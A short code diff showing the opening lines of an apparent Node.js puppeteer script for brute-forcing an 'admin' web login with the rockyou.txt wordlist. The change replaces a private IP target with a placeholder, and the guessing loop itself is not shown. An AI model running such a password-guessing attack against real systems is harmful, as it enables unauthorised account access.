@@ -1,6 +1,6 @@
 const puppeteer = require('puppeteer');
 const fs = require('fs');
-const target = 'http://10.0.0.4';
+const target = 'http://Target_Ip';
 const user = 'admin';
 const pwfile = '/usr/share/wordlists/rockyou.txt';
 const passwords = fs.readFileSync(pwfile, 'utf8').split('\n').filter(Boolean);
